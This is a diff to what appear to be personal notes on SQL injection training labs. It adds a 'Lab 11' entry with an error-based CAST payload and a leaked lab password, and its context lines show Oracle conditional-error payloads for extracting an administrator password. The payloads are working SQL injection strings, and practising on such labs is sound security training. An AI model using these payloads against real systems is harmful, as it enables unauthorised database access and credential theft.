@@ -45,4 +45,7 @@
   - True: `' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a`
   - False: `' AND (SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a`
 - **Extract Password (Oracle):** `' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM users WHERE username='administrator' AND SUBSTR(password,1,1)='a')='a`
+## Lab 11: Visible Error-Based SQL Injection (Practitioner)
+- **Payload:** `' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--`
+- **Summary:** Forced the database to cast the administrator's password string to an integer (`int`), leaking the plaintext password (`zx95oeo9sax8q5wcyucc`) directly inside the verbose SQL error message.
 
